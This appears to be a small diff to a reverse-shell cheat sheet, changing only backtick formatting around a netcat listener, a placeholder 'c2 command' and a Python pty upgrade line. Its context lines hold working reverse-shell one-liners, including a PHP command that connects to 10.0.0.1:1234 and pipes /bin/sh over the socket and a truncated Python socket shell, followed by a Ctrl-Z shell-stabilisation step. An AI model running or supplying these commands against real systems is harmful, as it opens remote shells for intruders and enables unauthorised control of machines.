@@ -23,9 +23,9 @@ python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOC
 php -r '$sock=fsockopen("10.0.0.1",1234);exec("/bin/sh -i <&3 >&3 2>&3");'
 
 
-`nc -lvnp ports`
-`c2 command`
-`python -c "import pty;pty.spawn(\"/bin/bash\")")`
+`nc -lvnp ports
+c2 command
+python -c "import pty;pty.spawn(\"/bin/bash\")")`
 
 control-Z
 
